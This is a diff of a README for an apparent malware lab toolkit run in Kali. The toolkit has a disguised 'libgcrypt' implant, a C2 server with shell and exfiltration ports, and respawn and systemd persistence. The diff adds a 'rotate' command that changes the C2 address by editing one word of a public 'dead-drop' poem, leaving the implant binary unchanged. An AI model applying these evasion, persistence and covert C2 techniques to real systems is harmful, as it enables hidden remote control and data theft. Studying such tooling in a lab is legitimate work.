@@ -17,7 +17,7 @@ poem).
 | `dash.css` | the published dead-drop poem (`On the Nature of Connection`). |
 | `dropbox_server.py` | serves `dash.css` locally on `127.0.0.1:8081` so the implant resolves offline. |
 | `c2_server.py` | the operator side: logs beacons (3778), runs shell commands (5001), accepts exfil (9999). |
-| `run-in-kali.sh` | runner (subcommands): `fg` default, `bg`, `supervise`, `stop`, `status`, `resolve`. |
+| `run-in-kali.sh` | runner (subcommands): `fg` default, `bg`, `supervise`, `stop`, `status`, `resolve`, `rotate`. |
 | `watchdog.sh` | respawn loop used by `bg`: relaunches the implant 2 s after it exits or is killed. |
 | `persist.sh` | install/uninstall a systemd unit (`Restart=always`) so it also survives reboot. |
 | `build-libgcrypt.sh` | rebuild `libgcrypt` natively inside Kali (guarantees a perfect glibc match). |
@@ -102,14 +102,20 @@ SUPPORT_URL=… ./libgcrypt --shell
 
 Rotation is a **one-word edit in a public file**, never a new binary:
 
-1. open `dash.css`
-2. change one byte-word, e.g. `driver` (92) → `glass` (201), under the anchor
-   `beyond the wall of …`
-3. `./run-in-kali.sh resolve` now prints `92.119.165.201`
+```bash
+./run-in-kali.sh rotate glass     # anchor 2: C2 92.119.165.74 -> 92.119.165.201
+./run-in-kali.sh resolve          # -> 92.119.165.201 fresh
+./run-in-kali.sh rotate string    # put it back -> 92.119.165.74
+```
+
+`rotate <word> [anchor]` (default anchor 2) rewrites the matching word in
+`dash.css`, prints the before/after C2 and the implant sha256 (proving it never
+changes), and aliases the new address on `lo`. Any dictionary word works, e.g.
+`driver` (92) → `glass` (201) under the anchor `beyond the wall of …`.
 
 The implant binary is byte-for-byte unchanged; only the public file changed.
-Edit `dropbox_server.py`'s served copy (this folder's `dash.css`) and restart it,
-or point `SUPPORT_URL` at a copy you edit live.
+You can also edit `dash.css` by hand and re-run `resolve`, or point
+`SUPPORT_URL` at a copy you edit live.
 
 ## Safety
 
